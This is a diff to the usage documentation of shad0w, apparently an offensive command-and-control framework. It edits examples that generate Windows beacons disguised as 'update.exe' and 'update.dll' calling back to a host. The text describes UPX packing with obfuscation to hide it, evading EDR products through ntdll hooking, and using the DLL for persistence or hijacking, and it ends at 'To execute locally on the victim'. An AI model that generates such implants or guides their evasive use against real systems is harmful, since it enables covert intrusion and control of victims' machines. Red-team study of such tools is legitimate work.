@@ -41,10 +41,10 @@ There is also support for Metasploit reverse_https stagers, which will be covere
 
 ### Payload
 
-The payload is controlled with the -p flag. The format consists of arch / os / security / static.
+Use the -p flag to set the payload. The format consists of arch/os/secure or static.
 
-To generate a 64-bit secure staged Windows beacon, the payload string would be `x64/windows/secure`.  
-To generate a static beacon, the payload string would be `x64/windows/secure/static`. 
+To generate a 64-bit Windows secure staged beacon, use `x64/windows/secure`.  
+To generate a 64-bit Windows static beacon, use `x64/windows/secure/static`. 
 
 Currently there is only support for 64-bit Windows. In the future, there will be a much wider range of architectures and operating systems supported.
 
@@ -70,7 +70,7 @@ The file used to store the generated beacon. This option is set with the -o flag
 
 ### No Shrink
 
-Because of the JSON library that the beacons uses, the file size can be quite big. To reduce the file size, the EXE will be compressed via [UPX](https://upx.github.io). Obfuscation methods are then leveraged to hide the fact that UPX was used. To skip this stage, use the -n flag.
+Because of the JSON library that the beacons use, the file size can be quite large. To reduce the file size, the EXE will be compressed via [UPX](https://upx.github.io). Obfuscation methods are then leveraged to hide the fact that UPX was used. This option is set with the -n flag.
 
 ### Debug Mode
 
@@ -78,10 +78,10 @@ To compile the beacon in debug mode, use the -d flag.
 
 ### Examples
 
-* Generate a secure staged beacon in EXE format.
+* Generate a 64-bit Windows secure staged beacon in EXE format.
 
 ```
-shad0w beacon -p x64/windows/secure -H 192.168.0.20 -f exe -o update-staged.exe
+shad0w beacon -p x64/windows/secure -f exe -H 192.168.0.20 -o update-staged.exe
 The secure payload makes heavy use of new Windows features and ntdll API hooking. This can
 make the payload a lot more resistant to EDR products, but can also make it more unstable.
 It has been tested on:
@@ -92,10 +92,10 @@ It may work on other systems as well.
 [+] Created update.exe (340992 bytes)
 ```
 
-* Generate a secure static beacon in EXE format.
+* Generate a 64-bit Windows secure static beacon in EXE format.
 
 ```
-shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f exe -o update.exe
+shad0w beacon -p x64/windows/secure/static -f exe -H 192.168.0.20 -o update.exe
 The secure payload makes heavy use of new Windows features and ntdll API hooking. This can
 make the payload a lot more resistant to EDR products, but can also make it more unstable.
 It has been tested on:
@@ -106,15 +106,26 @@ It may work on other systems as well.
 Static payloads can be very large and much easier to detect. For use in droppers, loaders, 
 exploits, etc, staged payloads are recommended as they are much smaller and easier to use.
 
-[+] Created update.exe (673792 bytes)
+[+] Created update.exe (379392 bytes)
 ```
 
-* Generate a secure static beacon in DLL format.  
+* Generate a 64-bit Windows secure static beacon in DLL format.  
 Size: 753648 bytes  
 This payload can be used for persistence or DLL hijacking.
 
 ```
-shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f dll -o update.dll
+shad0w beacon -p x64/windows/secure/static -f dll -H 192.168.0.20 -o update.dll
+The secure payload makes heavy use of new Windows features and ntdll API hooking. This can
+make the payload a lot more resistant to EDR products, but can also make it more unstable.
+It has been tested on:
+    x64 Windows 8.1, x64 Windows 10 (Pro & Enterprise)
+    x64 Windows Server 2019
+It may work on other systems as well.
+
+Static payloads can be very large and much easier to detect. For use in droppers, loaders, 
+exploits, etc, staged payloads are recommended as they are much smaller and easier to use.
+
+[+] Created update.dll (462320 bytes)
 ``` 
 
 To execute locally on the victim: 
